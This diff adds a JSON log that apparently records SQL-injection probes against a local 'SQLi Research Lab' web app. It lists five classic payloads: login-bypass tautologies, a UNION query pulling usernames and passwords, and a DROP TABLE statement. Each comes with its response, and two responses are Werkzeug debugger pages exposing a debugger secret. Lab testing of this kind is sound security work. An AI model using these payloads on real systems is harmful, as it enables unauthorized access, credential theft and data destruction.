@@ -1,0 +1,37 @@
+[
+    {
+        "payload": "' OR '1'='1",
+        "status_code": 200,
+        "response_time": 0.057,
+        "response_length": 2631,
+        "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>User Search | SQLi Research Lab</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n\n        \n\n<div class=\"eyebrow\">Research Module 02 / Database Exploration</div>\n\n<section class=\"panel\">\n    <h2>User Database Search</h2>\n    <p class=\"panel-description"
+    },
+    {
+        "payload": "' AND '1'='1' --",
+        "status_code": 200,
+        "response_time": 0.006,
+        "response_length": 2640,
+        "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>User Search | SQLi Research Lab</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n\n        \n\n<div class=\"eyebrow\">Research Module 02 / Database Exploration</div>\n\n<section class=\"panel\">\n    <h2>User Database Search</h2>\n    <p class=\"panel-description"
+    },
+    {
+        "payload": "' UNION SELECT username, password FROM users --",
+        "status_code": 500,
+        "response_time": 0.018,
+        "response_length": 14777,
+        "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.OperationalError: SELECTs to the left and right of UNION do not have the same number of result columns\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"VtMDEsLw2Umtvf6NuONU\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.OperationalError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.OperationalError: SELECTs to the left and right of UNION do not have the same number of result columns\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3"
+    },
+    {
+        "payload": "'; DROP TABLE users; --",
+        "status_code": 500,
+        "response_time": 0.043,
+        "response_length": 14582,
+        "response_body": "<!doctype html>\n<html lang=en>\n  <head>\n    <title>sqlite3.ProgrammingError: You can only execute one statement at a time.\n // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\">\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\">\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"VtMDEsLw2Umtvf6NuONU\";\n    </script>\n  </head>\n  <body style=\"background-color: #fff\">\n    <div class=\"debugger\">\n<h1>sqlite3.ProgrammingError</h1>\n<div class=\"detail\">\n  <p class=\"errormsg\">sqlite3.ProgrammingError: You can only execute one statement at a time.\n</p>\n</div>\n<h2 class=\"traceback\">Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\">\n  <h3></h3>\n  <ul><li><div class=\"frame\" id=\"frame-2938303881568\">\n  <h4>File <cite clas"
+    },
+    {
+        "payload": "' OR 1=1--",
+        "status_code": 200,
+        "response_time": 0.014,
+        "response_length": 2618,
+        "response_body": "\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <title>User Search | SQLi Research Lab</title>\n    <link rel=\"stylesheet\" href=\"/static/css/style.css\">\n</head>\n<body>\n\n    <header class=\"site-header\">\n        <div class=\"navbar\">\n            <a href=\"/\" class=\"logo\">ShopEase<span>.</span></a>\n\n            <nav class=\"main-nav\">\n                <a href=\"/\">Home</a>\n                <a href=\"/products/search\">Products</a>\n            </nav>\n\n            <div class=\"nav-account\">\n                \n                <a href=\"/login\">Login</a>\n                <a href=\"/register\" class=\"nav-button\">Register</a>\n                \n            </div>\n        </div>\n    </header>\n\n    <main class=\"container\">\n        \n        \n        \n\n        \n\n<div class=\"eyebrow\">Research Module 02 / Database Exploration</div>\n\n<section class=\"panel\">\n    <h2>User Database Search</h2>\n    <p class=\"panel-description"
+    }
+]
